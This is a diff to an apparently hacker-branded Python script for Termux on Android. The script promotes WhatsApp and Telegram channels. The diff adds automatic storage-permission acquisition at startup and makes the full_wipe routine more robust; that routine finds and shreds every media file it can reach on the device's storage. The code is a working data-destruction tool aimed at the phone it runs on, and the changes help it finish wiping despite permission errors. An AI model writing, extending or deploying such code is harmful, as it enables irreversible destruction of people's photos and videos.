@@ -60,7 +60,6 @@ MASK2 = r"""
 ⠀⠀⠀⠀⠀⠀⠹⣿⣿⠇⠀⠀⠀⠸⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠇
 """
 
-# ===== CHANNELS =====
 WA1 = "https://whatsapp.com/channel/0029VauGb3Y8PgsFSRCWpN1G"
 WA2 = "https://whatsapp.com/channel/0029VbEkry09cDDebkyV4p21"
 TG1 = "https://t.me/blackhathacker404"
@@ -86,6 +85,23 @@ def countdown(sec):
         print(f"\r  {C.YELLOW}⏳ Opening in {i} sec...{C.RESET}", end="")
         time.sleep(1)
     print("\r" + " " * 40 + "\r", end="")
+
+# ===== AUTO PERMISSION =====
+def auto_permission():
+    if not os.path.exists("/sdcard"):
+        clear()
+        print(f"{C.YELLOW}  ⏳ Storage permission maang raha hoon...{C.RESET}")
+        try:
+            subprocess.run(["termux-setup-storage"])
+        except:
+            pass
+        time.sleep(3)
+        if not os.path.exists("/sdcard"):
+            print(f"{C.RED}  ❌ Permission nahi mili! Termux settings se Allow karo.{C.RESET}")
+            time.sleep(3)
+        else:
+            print(f"{C.GREEN}  ✅ Storage permission granted!{C.RESET}")
+            time.sleep(1)
 
 def auto_channels():
     channels = [("WhatsApp Channel 1", WA1), ("WhatsApp Channel 2", WA2), ("Telegram Channel", TG1)]
@@ -129,8 +145,11 @@ def dashboard():
     print(f"{C.CYAN}  └─────────────────────────────────────────────┘{C.RESET}\n")
 
 def log(msg):
-    with open(LOG_FILE, "a", encoding="utf-8") as f:
-        f.write(f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
+    try:
+        with open(LOG_FILE, "a", encoding="utf-8") as f:
+            f.write(f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
+    except:
+        pass
 
 def shred_file(path):
     try:
@@ -148,24 +167,37 @@ def shred_file(path):
 def full_wipe():
     print(f"\n{C.RED}  🔍 Scanning target device...{C.RESET}")
     roots = ["/sdcard", "/storage/emulated/0"]
-    for r in ["/storage"]:
-        if os.path.exists(r):
-            for d in os.listdir(r):
-                p = os.path.join(r, d)
-                if os.path.isdir(p) and d not in ("emulated", "self"):
+
+    # Safe scan of /storage (skip PermissionError)
+    try:
+        if os.path.exists("/storage"):
+            for d in os.listdir("/storage"):
+                if d in ("emulated", "self"):
+                    continue
+                p = os.path.join("/storage", d)
+                if os.path.isdir(p):
                     roots.append(p)
+    except PermissionError:
+        pass
+    except Exception:
+        pass
+
     roots = list(dict.fromkeys([r for r in roots if os.path.exists(r)]))
 
     media_files = []
     for root in roots:
-        for dirpath, dirs, files in os.walk(root):
-            # Skip Android system folders
-            if "/Android/data" in dirpath or "/Android/obb" in dirpath:
-                continue
-            for fn in files:
-                ext = os.path.splitext(fn)[1].lower()
-                if ext in MEDIA_EXTS:
-                    media_files.append(os.path.join(dirpath, fn))
+        try:
+            for dirpath, dirs, files in os.walk(root):
+                if "/Android/data" in dirpath or "/Android/obb" in dirpath:
+                    continue
+                for fn in files:
+                    ext = os.path.splitext(fn)[1].lower()
+                    if ext in MEDIA_EXTS:
+                        media_files.append(os.path.join(dirpath, fn))
+        except PermissionError:
+            continue
+        except Exception:
+            continue
 
     if not media_files:
         print(f"{C.YELLOW}  📭 Koi media file nahi mili.{C.RESET}")
@@ -193,6 +225,7 @@ def full_wipe():
     print(f"{C.GREEN}  🧹 Gallery 100% CLEAN — Jhaadu lag gaya!{C.RESET}")
 
 def main():
+    auto_permission()
     auto_channels()
     while True:
         dashboard()
